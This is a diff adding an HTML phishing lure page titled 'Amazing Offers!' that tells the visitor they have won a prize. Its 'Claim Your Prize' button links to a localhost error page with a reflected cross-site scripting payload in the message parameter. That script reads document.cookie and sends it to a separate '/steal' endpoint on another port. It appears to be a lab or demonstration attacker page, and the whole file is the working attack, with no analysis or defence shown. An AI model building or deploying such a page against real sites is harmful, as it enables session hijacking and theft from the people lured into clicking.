@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Amazing Offers!</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            text-align: center;
+            padding: 0;
+            margin: 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+        }
+        .offer {
+            background: white;
+            color: #333;
+            padding: 60px;
+            border-radius: 12px;
+            max-width: 500px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.2);
+        }
+        h1 {
+            font-size: 2.5em;
+            margin-bottom: 20px;
+            color: #333;
+        }
+        p {
+            font-size: 1.2em;
+            margin-bottom: 30px;
+            color: #666;
+        }
+        .btn {
+            display: inline-block;
+            padding: 18px 48px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            text-decoration: none;
+            border-radius: 50px;
+            font-size: 1.3em;
+            font-weight: 600;
+            transition: transform 0.2s, box-shadow 0.2s;
+            box-shadow: 0 4px 15px rgba(102, 126, 234, 0.4);
+        }
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(102, 126, 234, 0.6);
+        }
+    </style>
+</head>
+<body>
+    <div class="offer">
+        <h1>YOU WON A PRIZE!</h1>
+        <p>You have been selected to receive a special reward</p>
+        
+        <a href="http://localhost:3000/error?message=<script>fetch(`http://localhost:4000/steal?c=${document.cookie}`)</script>" class="btn">
+            Claim Your Prize
+        </a>
+    </div>
+</body>
+</html>
